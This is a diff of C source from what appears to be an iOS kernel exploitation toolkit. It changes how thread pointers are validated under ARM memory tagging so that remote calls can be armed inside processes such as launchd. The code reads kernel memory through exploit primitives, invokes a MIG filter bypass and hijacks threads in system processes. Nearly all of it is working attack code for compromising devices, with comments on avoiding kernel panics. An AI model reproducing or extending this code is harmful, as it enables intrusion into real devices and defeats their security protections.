@@ -5584,6 +5584,31 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
     return krw_tro_tag_learned;
 }
 
+
+// Stored-form validation (#159 split from rc_entry_thread_belongs):
+// present the stored pointer as-is, read t_tro, require tro-zone PA
+// alignment, and exact-match the tro owner when that read lands.
+// Head resolution (#159) uses ONLY this path -- never the legacy
+// retag below, whose per-element IRG model is refuted (ARM IRG is a
+// stateful RGSR-LFSR random-tag generator, not address-derived).
+static bool rc_stored_thread_belongs(uint64_t thread, uint64_t task) {
+    if (!thread || !task || !is_kaddr_valid(thread)) return false;
+    if (!(((thread >> 56) & 0xf0ULL) == 0xf0ULL &&
+          ((thread >> 56) & 0xffULL) != 0xffULL &&
+          ((thread >> 48) & 0xffULL) == 0xffULL)) return false;
+    uint64_t troS = kread64(thread + off_thread_t_tro);
+    uint64_t troPA = 0;
+    if (troS && krw_tro_zone_elemsize &&
+        rc_pa_for_canon(rc_canonical_from_raw44(troS), &troPA) &&
+        ((troPA & 0x3fffULL) % krw_tro_zone_elemsize) == 0) {
+        uint64_t ttask = kread64(troS + off_thread_ro_tro_task);
+        if (ttask)
+            return rc_plain_kernel_ptr(ttask) == rc_plain_kernel_ptr(task);
+        return true;  // owner deref refused; tro plausibility stands
+    }
+    return false;
+}
+
 static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     if (!thread || !task || !is_kaddr_valid(thread)) return false;
     // Stored-form fast path (#158): device boots 14:07/14:16 proved
@@ -5597,24 +5622,17 @@ static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
     // owner read refuses, exact plain-compare wins when it lands.
     if (((thread >> 56) & 0xf0ULL) == 0xf0ULL &&
         ((thread >> 56) & 0xffULL) != 0xffULL &&
-        ((thread >> 48) & 0xffULL) == 0xffULL) {
-        uint64_t troS = kread64(thread + off_thread_t_tro);
-        uint64_t troPA = 0;
-        if (troS && krw_tro_zone_elemsize &&
-            rc_pa_for_canon(rc_canonical_from_raw44(troS), &troPA) &&
-            ((troPA & 0x3fffULL) % krw_tro_zone_elemsize) == 0) {
-            uint64_t ttask = kread64(troS + off_thread_ro_tro_task);
-            if (ttask)
-                return rc_plain_kernel_ptr(ttask) == rc_plain_kernel_ptr(task);
-            return true;  // owner deref refused; tro plausibility stands
-        }
-        return false;
-    }
+        ((thread >> 48) & 0xffULL) == 0xffULL)
+        return rc_stored_thread_belongs(thread, task);
     // NEVER dereference a raw entry: canonical forms fault the
     // tag check (071739) and stored-form entries carry transformed
     // tag bits vs the granule (panic 082305: attempted d, granule
-    // 8). Retag per-element via the validated IRG model first;
-    // unarmed/uncomputable entries fail soft here.
+    // 8). #159 CORRECTION: the per-element IRG retag below is
+    // REFUTED -- ARM IRG advances the RGSR_EL1 LFSR and picks a
+    // non-excluded tag from per-CPU state (DDI0602 pseudocode); no
+    // (address, seed) -> tag function exists to compute another
+    // element's granule tag. Legacy path retained inert (never
+    // armed on device); head resolution never reaches it.
     thread = rc_retag_thread_entry(thread);
     if (!thread || (((thread >> 56) & 0xffULL) == 0xffULL)) return false;
     uint64_t tro = rc_tro_tagged_from_raw(kread64(thread + off_thread_t_tro));
@@ -5632,6 +5650,10 @@ static bool rc_entry_thread_belongs(uint64_t thread, uint64_t task) {
 // the old walk read t_tro past the end of the thread object and never
 // validated a candidate. Unresolvable entries fall back to the raw
 // value so existing retry/diagnostic behavior is unchanged.
+//
+// #159: SUPERSEDED for task heads by rc_resolve_task_head (stored-
+// form only, fail-soft 0, never follows the legacy retag). Retained
+// for legacy callers; no #159-path code calls it.
 static uint8_t g_rc_thread_tag = 0;  // learned from dummy/self thread (threads zone)
 
 // Queue entries arrive in canonical (ff) or stored (transformed-
@@ -5641,6 +5663,17 @@ static uint8_t g_rc_thread_tag = 0;  // learned from dummy/self thread (threads 
 // the live zone struct) and rewrite it. Unarmed stored-form
 // entries fail soft (0) on wide-VA builds instead of ever reaching
 // a deref raw. (Legacy single-tag path kept for non-wide builds.)
+//
+// #159 CORRECTION: the armed per-element model in this function is
+// REFUTED. ARM IRG (irg x0,x0,x2 in ml_tag_range) does not derive
+// the tag from the address or from x2: x2 is the EXCLUDE mask, and
+// the tag comes from the per-CPU RGSR_EL1 LFSR state (DDI0602
+// AArch64_ChooseTagOrZero / AArch64_RandomTag). The 0xd555/0xaaab
+// constants are exclude masks, not seeds. rc_irg_tag_at's fitted
+// formula therefore cannot present arbitrary elements; the armed
+// branch never fires on device and is retained inert. Thread
+// entries are resolved head-only via stored form
+// (rc_resolve_task_head); links are never followed.
 static uint64_t rc_retag_thread_entry(uint64_t v) {
     if (!v) return v;
     uint64_t top = v >> 56;
@@ -5687,7 +5720,7 @@ static void rc_learn_thread_tag(uint64_t thread) {
         g_rc_thread_tag = (uint8_t)(top & 0x0fULL);
 }
 
-static uint64_t rc_thread_from_task_entry(uint64_t entry, uint64_t task) {
+__attribute__((unused)) static uint64_t rc_thread_from_task_entry(uint64_t entry, uint64_t task) {
     if (!entry || !is_kaddr_valid(entry) || !task) return entry;
     if (entry == task + off_task_threads_next) return entry;
     rc_learn_thread_tag(g_RC_dummyThreadAddr);
@@ -5718,6 +5751,31 @@ static uint64_t rc_thread_from_task_entry(uint64_t entry, uint64_t task) {
     return tagged;
 }
 
+
+// #159 head-only resolution: task->threads.next is the ONLY entry
+// resolved by dereference on 24A446. Stored-form thread pointers
+// dereference correctly for head elements on every observed boot
+// (#143 head tag-match, #152 idx0, #156/#158 walk starts), while
+// tail/oldest elements mismatch (stored != granule; panics
+// 140734/141804/143359). ARM IRG tags are stateful-random (RGSR
+// LFSR), never computable from the address, so no presentation
+// exists for arbitrary elements: the walk arms ONLY the head
+// candidate and never follows links. Fail-soft 0 (no deref of an
+// unvalidated form) when no stored candidate validates.
+static uint64_t rc_resolve_task_head(uint64_t entry, uint64_t task) {
+    if (!entry || !is_kaddr_valid(entry) || !task) return 0;
+    if (entry == task + off_task_threads_next) return entry;
+    if (rc_stored_thread_belongs(entry, task)) return entry;
+    if (off_thread_task_threads_next && entry > off_thread_task_threads_next) {
+        uint64_t base = entry - off_thread_task_threads_next;
+        if (rc_stored_thread_belongs(base, task)) return base;
+    }
+    printf("[RC] head-resolve: stored candidates rejected for task %#llx entry %#llx — failing soft (no deref)\n",
+           (unsigned long long)task, (unsigned long long)entry);
+    fflush(stdout);
+    return 0;
+}
+
 uint64_t retry_first_thread(bool useMigFilterBypass) {
     if (useMigFilterBypass)
         mig_bypass_pause();
@@ -5728,7 +5786,7 @@ uint64_t retry_first_thread(bool useMigFilterBypass) {
         mig_bypass_resume();
 
     uint64_t first = kread64(g_RC_taskAddr + off_task_threads_next);
-    return rc_thread_from_task_entry(first, g_RC_taskAddr);
+    return rc_resolve_task_head(first, g_RC_taskAddr);
 }
 
 // Abort helper for init_remote_call_internal: on any failure AFTER a target
@@ -5979,7 +6037,12 @@ static void rc_autopsy_task_threads(const char *label, uint64_t taskAddr, uint64
     printf("[AUTOPSY] %s task=0x%llx (kernel base 0x%llx)\n",
            label, (unsigned long long)taskAddr, (unsigned long long)g_kernel_base);
     fflush(stdout);
-    uint64_t first = rc_thread_from_task_entry(kread64(taskAddr + off_task_threads_next), taskAddr);
+    uint64_t first = rc_resolve_task_head(kread64(taskAddr + off_task_threads_next), taskAddr);
+    if (!first) {
+        printf("[AUTOPSY] %s: #159 head resolution failed — dump skipped (no deref)\n", label);
+        fflush(stdout);
+        return;
+    }
     uint64_t th = first;
     for (int i = 0; i < RC_AUTOPSY_MAX_THREADS && th && kaddr_is_mapped(th, 8); i++) {
         if (clock_gettime_nsec_np(CLOCK_MONOTONIC_RAW) > deadlineNs) {
@@ -6015,10 +6078,12 @@ static void rc_autopsy_task_threads(const char *label, uint64_t taskAddr, uint64
             if (found == 0)
                 printf("[AUTOPSY]   (no kernel-text return addresses on stack)\n");
         }
-        uint64_t next = kread64(th + off_thread_task_threads_next);
-        next = rc_thread_from_task_entry(next, taskAddr);
-        if (next == th || next == first) break;   // cycle guard
-        th = next;
+        // #159 head-only: do not follow links (tail stored tags
+        // != granule; see rc_resolve_task_head). Dump covers the
+        // head thread only.
+        printf("[AUTOPSY] %s: #159 head-only — thread list not followed\n", label);
+        fflush(stdout);
+        break;
     }
 }
 
@@ -6826,7 +6891,21 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             destroy_remote_call();
             return -1;
         }
-        firstThread = rc_thread_from_task_entry(firstThread, g_RC_taskAddr);
+        firstThread = rc_resolve_task_head(firstThread, g_RC_taskAddr);
+        if (!firstThread) {
+            // #159: head resolution failed soft -- no deref attempted.
+            // A fresh attempt re-reads the head (churn may replace it).
+            printf("[RC] init: #159 head-only resolution failed for %s — attempt %d/%d, %s\n",
+                   process, armAttempt, kMaxArmAttempts,
+                   armAttempt < kMaxArmAttempts ? "retrying fresh" : "giving up");
+            fflush(stdout);
+            if (armAttempt == kMaxArmAttempts) {
+                remote_call_note_init_failure(RemoteCallInitFailureNoTargetThreads, targetPid);
+                destroy_remote_call();
+                return -1;
+            }
+            continue;
+        }
         uint64_t currThread = firstThread;
         retryCount = 0;
         validThreadCount = 0;
@@ -7094,60 +7173,17 @@ static int init_remote_call_internal(const char* process, bool useMigFilterBypas
             continue;
         }
 
-        uint64_t next = kread64(currThread + off_thread_task_threads_next);
-        next = rc_thread_from_task_entry(next, g_RC_taskAddr);
-        walkedLinks++;
-        if (!next || !is_kaddr_valid(next)) {
-            if (!validThreadCount && !walkSkips) {
-                printf("[%s:%d] Got empty next thread. Retry\n", __FUNCTION__, __LINE__);
-                firstThread = retry_first_thread(useMigFilterBypass);
-                currThread = firstThread;
-                retryCount++;
-                continue;
-            } else {
-                // Round 8: say WHICH break this is. A NULL link is the genuine
-                // list terminator; a nonzero-but-invalid link is corruption.
-                // Verdict heuristic: launchd owns dozens of threads, so a list
-                // ending after only a handful of links is a stale/corrupt
-                // chain, not end-of-list.
-                printf("[RC] walk: thread-list link %s after %d link(s) "
-                       "(candidates=%d armed=%d skips=%d) — %s\n",
-                       next ? "INVALID (corrupt)" : "NULL",
-                       walkedLinks, validThreadCount, successThreadCount, walkSkips,
-                       (next && !is_kaddr_valid(next)) || walkedLinks < 8
-                           ? "STALE/CORRUPT link — launchd has far more threads"
-                           : "likely end-of-list");
-                break;
-            }
-        }
-        // Round 26: cycle detection. A NULL/invalid link is handled above; a
-        // VALID link that points back at an already-processed thread means the
-        // list lassoed itself mid-walk (churn re-linked a freed slot). Break
-        // with the stale/corrupt verdict — following it would re-arm the same
-        // threads and eat the rest of the 64-link budget on duplicates.
-        bool linkCycles = false;
-        for (int wi = 0; wi < walkedThreadCount; wi++) {
-            if (walkedThreads[wi] == next) { linkCycles = true; break; }
-        }
-        if (linkCycles) {
-            printf("[RC] walk: thread-list CYCLE after %d link(s) (revisit "
-                   "%#llx, candidates=%d armed=%d skips=%d) — list mutated "
-                   "mid-walk; ending walk\n",
-                   walkedLinks, next, validThreadCount, successThreadCount,
-                   walkSkips);
-            break;
-        }
-        if (walkedThreadCount < (int)(sizeof(walkedThreads)/sizeof(walkedThreads[0])))
-            walkedThreads[walkedThreadCount++] = currThread;
-        // Round 17: the round-16 proximity gate that used to live here was
-        // REMOVED. It ended walks on legitimate links — on this kernel the
-        // threads zone spans far more than the 16 MB window (live 20.log
-        // 12:28:39: a real link 0x25bc000 (~37 MB) away; only 1 of 6 target
-        // threads got armed, warm-up stalled). Safety now rests on the
-        // loop-top ksafe-mapped gate, which checks REAL committed-ness of the
-        // next candidate before any dereference instead of guessing by
-        // distance.
-        currThread = next;
+        // #159 head-only: NEVER follow thread links. Stored tags on
+        // tail/oldest elements mismatch the granule tag (panics
+        // 140734/141804/143359) and ARM IRG tags are stateful-random
+        // (RGSR LFSR), not computable -- following a link is a panic
+        // lottery with no correct presentation. The head candidate
+        // was just processed (armed or skipped above); end the walk
+        // here. One armed thread suffices for the trap wait.
+        printf("[RC] walk: #159 head-only — stopping after first candidate (armed=%d skips=%d); links not followed\n",
+               successThreadCount, walkSkips);
+        fflush(stdout);
+        break;
     }
 
     if(useMigFilterBypass)
